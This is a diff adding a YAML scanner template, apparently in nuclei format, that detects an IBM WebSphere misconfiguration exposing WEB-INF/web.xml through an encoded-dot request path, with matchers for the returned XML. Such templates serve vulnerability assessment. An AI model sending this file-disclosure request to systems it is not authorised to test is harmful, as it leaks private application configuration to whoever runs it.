@@ -1,0 +1,32 @@
+id: ibm-websphere-xml
+name: IBM WebSphere Application - Source File Exposure
+author: r3nz0
+severity: medium
+description: Disclose application specific files contained within the war file, including files under the web-inf and meta-inf directories.
+tags:
+- ibm
+- websphere
+- exposure
+- misconfig
+- vuln
+- nuclei
+references:
+- https://www.acunetix.com/vulnerabilities/web/ibm-websphere-weblogic-application-source-file-exposure/
+info:
+  cwe-id: CWE-219
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /iojs/%2e/WEB-INF/web.xml
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - </web-app>
+    - <servlet>
+  - type: status
+    status:
+    - 200
